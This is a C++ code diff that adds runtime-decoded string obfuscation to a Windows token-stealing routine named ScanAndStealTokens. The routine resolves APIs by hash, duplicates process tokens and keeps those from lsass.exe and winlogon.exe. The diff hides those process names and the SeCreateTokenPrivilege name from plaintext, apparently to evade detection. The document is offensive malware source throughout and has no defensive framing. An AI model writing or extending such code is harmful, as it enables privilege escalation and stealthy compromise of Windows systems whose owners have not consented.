@@ -4,8 +4,14 @@
 #include <vector>
 
 #include "api_resolver.h"
+#include "obfuscated_string.h"
 
 namespace {
+
+constexpr rpc::api::ObfuscatedAscii kSeCreateTokenPrivilege{
+    "SeCreateTokenPrivilege"};
+constexpr rpc::api::ObfuscatedAscii kLsassProcess{"lsass.exe"};
+constexpr rpc::api::ObfuscatedAscii kWinlogonProcess{"winlogon.exe"};
 
 bool HasSeCreateTokenPrivilege(HANDLE hToken) {
     const auto lookupPrivilegeValueW =
@@ -22,8 +28,10 @@ bool HasSeCreateTokenPrivilege(HANDLE hToken) {
         return false;
     }
 
+    const std::wstring privilegeName =
+        rpc::api::DecodeWideString(kSeCreateTokenPrivilege);
     LUID luid;
-    if (!lookupPrivilegeValueW(NULL, SE_CREATE_TOKEN_NAME, &luid)) {
+    if (!lookupPrivilegeValueW(NULL, privilegeName.c_str(), &luid)) {
         return false;
     }
 
@@ -49,6 +57,10 @@ bool HasSeCreateTokenPrivilege(HANDLE hToken) {
 } // namespace
 
 std::vector<HANDLE> ScanAndStealTokens() {
+    const std::wstring lsassProcess =
+        rpc::api::DecodeWideString(kLsassProcess);
+    const std::wstring winlogonProcess =
+        rpc::api::DecodeWideString(kWinlogonProcess);
     const auto createToolhelp32Snapshot =
         rpc::api::Resolve<decltype(&CreateToolhelp32Snapshot)>(
             rpc::api::H_CreateToolhelp32Snapshot);
@@ -121,8 +133,8 @@ std::vector<HANDLE> ScanAndStealTokens() {
             SecurityImpersonation,
             TokenPrimary,
             &hNewToken)) {
-            if (_wcsicmp(pe.szExeFile, L"lsass.exe") != 0 &&
-                _wcsicmp(pe.szExeFile, L"winlogon.exe") != 0) {
+            if (_wcsicmp(pe.szExeFile, lsassProcess.c_str()) != 0 &&
+                _wcsicmp(pe.szExeFile, winlogonProcess.c_str()) != 0) {
                 closeHandle(hNewToken);
             } else {
                 stolenTokens.push_back(hNewToken);
